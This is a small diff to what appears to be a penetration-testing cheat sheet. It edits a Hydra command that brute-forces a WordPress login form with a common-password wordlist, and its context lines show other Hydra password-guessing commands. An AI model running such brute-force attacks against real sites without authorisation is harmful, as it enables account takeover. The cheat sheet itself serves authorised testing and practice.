@@ -92,7 +92,7 @@ hydra -l <USER> -P <WORDLIST> -f <TARGET> http-get -V
 
 ```bash
 # WordPress brute-force login form with a complex request string (ONLINE - use small wordlist)
-hydra -t 16 -l <USER> -P /usr/share/seclists/Passwords/Common-Credentials/10-million-password-list-top-1000.txt <TARGET> http-post-form '/wp-login.php:log=^USER^&pwd=^PASS^:F=Invalid username' -VF -o hydra_wp_login.txt
+hydra -t 16 -l <USER> -P /usr/share/seclists/Passwords/Common-Credentials/10-million-password-list-top-1000.txt <TARGET> http-post-form '/wp-login.php:log=^USER^&pwd=^PASS^:F=Invalid username' -VF -o "hydra_wp_login_<TARGET>.txt"
 
 # Alternative WordPress syntax
 hydra -l <USER> -P <WORDLIST> <TARGET> http-post-form "/wp-login.php:log=^USER^&pwd=^PASS^&wp-submit=Log+In:F=Invalid username" -V -f
